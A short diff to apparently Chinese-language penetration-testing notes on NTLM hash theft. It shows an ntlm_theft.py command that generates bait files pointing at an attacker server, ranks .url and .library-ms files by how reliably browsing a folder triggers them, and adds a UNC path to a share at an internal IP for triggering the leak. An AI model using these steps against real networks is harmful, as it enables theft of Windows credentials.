@@ -2215,6 +2215,11 @@ ntlm_theft.py --generate all --server $IP --filename anyname
 2. **`anyname-(icon).url`（次选）**：同样浏览目录时图标加载触发，很可靠。
 3. **`anyname.library-ms`**：也是浏览触发，备选，部分环境拦截。
 
+在windows里面触发：
+\\10.1.219.178\File-Share
+
+
+
 
 
 time! 
